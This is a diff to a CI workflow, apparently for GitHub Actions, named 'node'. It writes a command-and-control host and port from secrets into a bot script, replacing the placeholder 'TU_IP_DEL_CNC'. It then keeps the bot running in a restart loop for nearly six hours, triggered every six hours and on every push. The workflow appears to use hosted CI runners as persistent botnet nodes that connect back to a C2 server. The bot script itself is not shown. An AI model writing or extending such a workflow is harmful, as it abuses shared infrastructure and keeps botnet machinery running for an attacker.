@@ -2,6 +2,7 @@ name: node
 
 on:
   workflow_dispatch:
+  push:
   schedule:
     - cron: "0 */6 * * *"
 
@@ -18,12 +19,16 @@ jobs:
       - uses: actions/setup-python@v5
         with:
           python-version: "3.12"
-      - name: connect
+      - name: config
         env:
-          PYBOT_TOKEN: ${{ secrets.PYBOT_TOKEN }}
           C2_HOST: ${{ secrets.C2_HOST }}
           C2_PORT: ${{ secrets.C2_PORT }}
         run: |
-          sed -i "s/TU_IP_DEL_CNC/$C2_HOST/" bot.py
-          sed -i "s/^C2_PORT.*/C2_PORT = $C2_PORT/" bot.py
-          timeout 20700 python bot.py || true
+          sed -i "s|TU_IP_DEL_CNC|$C2_HOST|" bot.py
+          sed -i "s|^C2_PORT.*|C2_PORT = $C2_PORT|" bot.py
+          grep -E "^C2_HOST|^C2_PORT" bot.py
+      - name: connect
+        env:
+          PYBOT_TOKEN: ${{ secrets.PYBOT_TOKEN }}
+        run: |
+          timeout 20700 bash -c 'while :; do python bot.py; sleep 15; done' || true
